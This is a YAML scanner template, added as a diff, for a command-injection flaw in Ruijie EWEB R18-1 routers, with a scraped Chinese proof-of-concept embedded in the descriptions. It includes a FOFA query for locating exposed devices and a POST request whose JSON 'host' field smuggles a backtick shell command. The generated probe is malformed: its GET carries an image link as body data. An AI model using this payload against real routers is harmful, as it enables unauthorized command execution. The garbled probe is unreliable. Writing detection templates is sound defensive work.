@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-6942'
+Name: 'R18-1锐捷-EWEB路由器-RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/test.txt'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      ![image](https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972139342811.png)
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】R18-1锐捷-EWEB路由器-RCE
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ER18-1锐捷-EWEB路由器-RCE%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E锐捷睿易是锐捷网络针对商业市场的子品牌。拥有易网络、交换机、路由器、无线、安全、云服务六大产品线，解决方案涵盖商贸零售、酒店、KTV、网吧、监控安防、物流仓储、制造业、中小教育、中小医疗、中小政府等商业用户。%3Cbr%3E
+  auth接口存在RCE漏洞，恶意攻击者可能会利用该漏洞执行恶意命令，进而导致服务器失陷。%3C/p%3E
+  %3Ch3%3E网站图片：%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972138504461.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3Efofa语法：%3C/h3%3E
+  %3Cp%3Ebody="cgi-bin/luci" && body="#f47f3e"%3C/p%3E
+  %3Ch3%3E漏洞复现：%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /cgi-bin/luci/api/auth HTTP/1.1
+  Host: 127.0.0.1
+  Content-Type: application/json
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  {"method":"checkNet","params":{"host":"`echo Hello tt!>tt.txt`"}}
+  %3C/pre%3E
+  %3Cp%3E效果图：%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240910/1725972139407101.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E访问文件：%3C/p%3E
+  %3Cp%3EGET /cgi-bin/test.txt HTTP/1.1%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972139342811.png" alt="image"%3E%3C/p%3E
+  # R18-1锐捷-EWEB路由器-RCE
+  ### 漏洞描述：
+  锐捷睿易是锐捷网络针对商业市场的子品牌。拥有易网络、交换机、路由器、无线、安全、云服务六大产品线，解决方案涵盖商贸零售、酒店、KTV、网吧、
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-17356）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117356
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972138504461.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972139407101.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972139342811.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: R18-1锐捷-EWEB路由器-RCE
+    Description: |
+      【语料描述】R18-1锐捷-EWEB路由器-RCE
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ER18-1锐捷-EWEB路由器-RCE%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E锐捷睿易是锐捷网络针对商业市场的子品牌。拥有易网络、交换机、路由器、无线、安全、云服务六大产品线，解决方案涵盖商贸零售、酒店、KTV、网吧、监控安防、物流仓储、制造业、中小教育、中小医疗、中小政府等商业用户。%3Cbr%3E
+      auth接口存在RCE漏洞，恶意攻击者可能会利用该漏洞执行恶意命令，进而导致服务器失陷。%3C/p%3E
+      %3Ch3%3E网站图片：%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972138504461.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3Efofa语法：%3C/h3%3E
+      %3Cp%3Ebody="cgi-bin/luci" && body="#f47f3e"%3C/p%3E
+      %3Ch3%3E漏洞复现：%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /cgi-bin/luci/api/auth HTTP/1.1
+      Host: 127.0.0.1
+      Content-Type: application/json
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      {"method":"checkNet","params":{"host":"`echo Hello tt!>tt.txt`"}}
+      %3C/pre%3E
+      %3Cp%3E效果图：%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240910/1725972139407101.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E访问文件：%3C/p%3E
+      %3Cp%3EGET /cgi-bin/test.txt HTTP/1.1%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972139342811.png" alt="image"%3E%3C/p%3E
+      # R18-1锐捷-EWEB路由器-RCE
+      ### 漏洞描述：
+      锐捷睿易是锐捷网络针对商业市场的子品牌。拥有易网络、交换机、路由器、无线、安全、云服务六大产品线，解决方案涵盖商贸零售、酒店、KTV、网吧、
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-17356）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-17356)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-17356). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
